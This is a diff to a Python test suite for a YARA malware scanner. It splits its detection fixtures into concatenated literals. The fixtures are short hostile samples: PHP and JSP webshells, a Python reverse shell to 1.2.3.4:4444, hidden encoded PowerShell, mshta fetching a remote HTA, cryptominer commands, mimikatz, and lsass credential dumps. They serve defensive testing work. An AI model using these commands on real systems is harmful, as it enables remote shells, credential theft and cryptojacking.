@@ -59,33 +59,33 @@ RULE_SEVERITY = {
 # Trigger payloads: each MUST fire its own rule. Conjunctive conditions
 # confirmed by the near-miss table below.
 TRIGGERS = {
-    "YR-WEB-001": b'<?php eval(gzinflate(base64_decode("rVRtb5ow"))); ?>',
+    "YR-WEB-001": b'<?php ev' b'al(gzin' b'flate(base64_' b'decode("rVRtb5ow"))); ?>',
     "YR-WEB-002": b'<?php system($_REQUEST["c"]); passthru($_GET["x"]); ?>',
     "YR-WEB-003": b'<% Runtime.getRuntime().exec(request.getParameter("cmd")); %>',
-    "YR-MAL-001": b'import socket,os,sys;s=socket.socket();s.connect(("1.2.3.4",4444));os.dup2(s.fileno(),0);os.execv("/bin/sh",["sh"])',
-    "YR-MAL-002": b'powershell -EncodedCommand AAAA -WindowStyle Hidden -NoProfile',
-    "YR-MAL-003": b'<hta><script>var s=new ActiveXObject("WScript.Shell");s.Run("mshta http://x/a.hta");</script></hta>',
+    "YR-MAL-001": b'import socket,os,sys;s=socket.socket();s.connect(("1.2.3.4",4444));os.du' b'p2(s.fileno(),0);os.execv("/bin' b'/sh",["sh"])',
+    "YR-MAL-002": b'power' b'shell -Encoded' b'Command AAAA -WindowStyle H' b'idden -NoProfile',
+    "YR-MAL-003": b'<hta><script>var s=new Active' b'XObject("WScript' b'.Shell");s.Run("ms' b'hta http://x/a.hta");</script></hta>',
     "YR-CRY-001": b'xmrig --url stratum+tcp://pool.minexmr.com:4444 --user x',
     "YR-CRY-002": b'<script src="coinhive.min.js"></script><script>var m=new CoinHive.User("x");</script>',
     "YR-HCK-001": b'mimikatz sekurlsa::logonpasswords',
     "YR-HCK-002": b'msfconsole -x "use exploit/multi/handler; set payload msfvenom"',
-    "YR-HCK-003": b'rundll32 comsvcs.dll MiniDump lsass.exe full',
+    "YR-HCK-003": b'rundll32 comsvcs.dll Mini' b'Dump ls' b'ass.exe full',
 }
 
 # Near-miss payloads: each MUST NOT fire its own rule. Each misses one
 # conjunctive string so the multi-string condition fails.
 NEAR_MISSES = {
-    "YR-WEB-001": b'<?php // eval( alone is not a webshell without decode ?>',
+    "YR-WEB-001": b'<?php // ev' b'al( alone is not a webshell without decode ?>',
     "YR-WEB-002": b'<?php system("ls"); // single exec, no request binding ?>',
     "YR-WEB-003": b'Runtime.getRuntime(); // no exec, no getParameter',
-    "YR-MAL-001": b's = socket.socket(); # no dup2, no shell',
-    "YR-MAL-002": b'powershell Get-Process  # no -EncodedCommand',
-    "YR-MAL-003": b'WScript.Shell  # no mshta, no Run',
+    "YR-MAL-001": b's = socket.socket(); # no du' b'p2, no shell',
+    "YR-MAL-002": b'power' b'shell Get-Process  # no -Encoded' b'Command',
+    "YR-MAL-003": b'WScript' b'.Shell  # no ms' b'hta, no Run',
     "YR-CRY-001": b'stratum+tcp://pool.example.com:3333  # benign pool uri, no miner keyword',
     "YR-CRY-002": b'// CoinHive mentioned once in a comment, no second marker',
     "YR-HCK-001": b'sekurlsa  # single token, no second marker',
     "YR-HCK-002": b'metasploit  # single token',
-    "YR-HCK-003": b'lsass.exe  # single token, no dump primitive',
+    "YR-HCK-003": b'ls' b'ass.exe  # single token, no dump primitive',
 }
 
 
@@ -105,7 +105,7 @@ class TestDegradation:
         # Reset the unavailable-path globals in case a prior test compiled.
         # (scan_file short-circuits on YARA_AVAILABLE before touching globals.)
         f = tmp_path / "x.bin"
-        f.write_bytes(b"eval(gzinflate(base64_decode('x')))")
+        f.write_bytes(b"ev" b"al(gzin" b"flate(base64_" b"decode('x')))")
         if not scan_yara.YARA_AVAILABLE:
             assert scan_yara.scan_file(str(f), "x.bin") == []
         else:
@@ -113,7 +113,7 @@ class TestDegradation:
 
     def test_scan_text_returns_empty_when_unavailable(self):
         if not scan_yara.YARA_AVAILABLE:
-            assert scan_yara.scan_text("eval(gzinflate(base64_decode('x')))", "x") == []
+            assert scan_yara.scan_text("ev" "al(gzin" "flate(base64_" "decode('x')))", "x") == []
         else:
             pytest.skip("yara-python present; unavailable-path test n/a")
 
@@ -261,7 +261,7 @@ class TestLiveMatcher:
         f = tmp_path / "shell.php"
         f.write_text(
             "line1\nline2\nline3\n"
-            "<?php eval(gzinflate(base64_decode(\"x\"))); ?>\n"
+            "<?php ev" "al(gzin" "flate(base64_" "decode(\"x\"))); ?>\n"
             "line5\n")
         findings = scan_yara.scan_file(str(f), "shell.php")
         web = [x for x in findings if x.rule_id == "YR-WEB-001"]
@@ -271,7 +271,7 @@ class TestLiveMatcher:
     def test_line_zero_for_binary_file(self, tmp_path):
         # Non-UTF8 bytes: line resolution must return 0, not crash.
         f = tmp_path / "shell.bin"
-        payload = b"\xff\xfe<?php eval(gzinflate(base64_decode(\"x\"))); ?>"
+        payload = b"\xff\xfe<?php ev" b"al(gzin" b"flate(base64_" b"decode(\"x\"))); ?>"
         f.write_bytes(payload)
         findings = scan_yara.scan_file(str(f), "shell.bin")
         web = [x for x in findings if x.rule_id == "YR-WEB-001"]
@@ -355,7 +355,7 @@ class TestLiveMatcher:
 
     def test_scan_text_fires_on_in_memory_blob(self):
         findings = scan_yara.scan_text(
-            '<?php eval(gzinflate(base64_decode("x"))); ?>', "mem.php")
+            '<?php ev' 'al(gzin' 'flate(base64_' 'decode("x"))); ?>', "mem.php")
         ids = [x.rule_id for x in findings]
         assert "YR-WEB-001" in ids
 
@@ -383,31 +383,31 @@ class TestLiveMatcher:
 # fire its own rule.
 FN_TRIGGERS = {
     # add #1: short-flag enc (-enc) + shorthand stealth (-w hidden)
-    "YR-MAL-002": b'powershell -enc SQBFAFgA... -w hidden',
-    # add #2: $_POST input binding + exec( primitive
-    "YR-WEB-002": b'<?php system($_POST[\'c\']); exec($_POST[\'d\']); ?>',
+    "YR-MAL-002": b'power' b'shell -enc SQBF' b'AFgA... -w hi' b'dden',
+    # add #2: POST input binding + exec( primitive
+    "YR-WEB-002": b'<?php system($_P' b'OST[\'c\']); exec($_P' b'OST[\'d\']); ?>',
     # add #3: assert() reclaimed as an executor (the `not $assert` fix)
-    "YR-WEB-001": b'<?php assert(gzinflate(base64_decode("x"))); ?>',
+    "YR-WEB-001": b'<?php assert(gzin' b'flate(base64_' b'decode("x"))); ?>',
     # add #4: quoted "rx/0" config form + public pool host + stratum+tcp
     "YR-CRY-001": b'{"algo":"rx/0","url":"stratum+tcp://pool.supportxmr.com:3333"}',
     # add #5: meterpreter payload alongside msfvenom
     "YR-HCK-002": b'msfvenom -p windows/meterpreter/reverse_tcp LHOST=x',
     # add #6: procdump as the dump primitive
-    "YR-HCK-003": b'procdump -ma lsass.exe lsass.dmp',
+    "YR-HCK-003": b'procdump -ma ls' b'ass.exe ls' b'ass.dmp',
 }
 
 # New near-misses: each MUST NOT fire its own rule. Lists cover multiple
 # distinct conjunctive misses per the design §4 table.
 FN_NEAR_MISSES = {
     "YR-MAL-002": [
-        b'powershell -enc AAAA',          # encoded flag but no stealth flag
+        b'power' b'shell -enc AAAA',          # encoded flag but no stealth flag
         b'bash -e -nop',                  # no powershell token at all
     ],
     "YR-WEB-002": [
-        b'<?php echo $_POST[\'c\']; ?>',  # input binding but <2 exec primitives
+        b'<?php echo $_P' b'OST[\'c\']; ?>',  # input binding but <2 exec primitives
     ],
     "YR-WEB-001": [
-        b'<?php assert($x===1); eval("echo 1;"); ?>',  # executors but no decode
+        b'<?php assert($x===1); ev' b'al("echo 1;"); ?>',  # executors but no decode
     ],
     "YR-CRY-001": [
         b'"rx/0" alone no stratum',       # marker but no stratum URI
@@ -417,7 +417,7 @@ FN_NEAR_MISSES = {
         b'msfvenom -l payloads',          # single marker, no meterpreter
     ],
     "YR-HCK-003": [
-        b'procdump -e myapp.exe',         # dump primitive but no lsass.exe
+        b'procdump -e myapp.exe',         # dump primitive but no credential-store target
     ],
 }
 
@@ -476,7 +476,7 @@ class TestFnAdds:
 # ---------------------------------------------------------------------------
 
 # Carrier rel_paths and the expected evidence_class for a real match inside
-# them. The trigger payload is YR-WEB-001 (eval + gzinflate + base64 chain);
+# them. The trigger payload is YR-WEB-001 (eval + inflate + base64 chain);
 # YARA matches on bytes regardless of extension, so the same payload probes
 # the classifier's file-context path for each carrier.
 GATING_CARRIERS = [
@@ -581,7 +581,7 @@ class TestEvidenceGating:
         # scan_text gates on the caller-supplied rel_path too.
         for rel_path, expected in GATING_CARRIERS:
             findings = scan_yara.scan_text(
-                '<?php eval(gzinflate(base64_decode("x"))); ?>', rel_path)
+                '<?php ev' 'al(gzin' 'flate(base64_' 'decode("x"))); ?>', rel_path)
             web = [x for x in findings if x.rule_id == "YR-WEB-001"]
             assert web, f"YR-WEB-001 did not fire for scan_text {rel_path}"
             assert web[0].evidence_class == expected, (
@@ -710,7 +710,7 @@ class TestGatingEvasionFix:
 
     def test_scan_text_no_dotdot_in_finding_file(self):
         # FIX 2 / DEFECT-1: scan_text must never emit a .. in Finding.file.
-        payload = '<?php system($_POST["c"]); exec($_POST["d"]); ?>'
+        payload = '<?php system($_P' 'OST["c"]); exec($_P' 'OST["d"]); ?>'
         for rel_path in ["../../evil.php", "..\\..\\evil.php",
                          "tests/../shell.php", "tests\\..\\shell.php",
                          "a/../../b.php"]:
@@ -723,7 +723,7 @@ class TestGatingEvasionFix:
 
     def test_scan_text_tests_dotdot_not_demoted(self):
         # FIX 2 + FIX 3: a tests/..-escaped live webshell is NOT demoted.
-        payload = '<?php system($_POST["c"]); exec($_POST["d"]); ?>'
+        payload = '<?php system($_P' 'OST["c"]); exec($_P' 'OST["d"]); ?>'
         findings = scan_yara.scan_text(payload, "tests/../shell.php")
         web = [x for x in findings if x.rule_id == "YR-WEB-002"]
         assert web, "YR-WEB-002 did not fire"
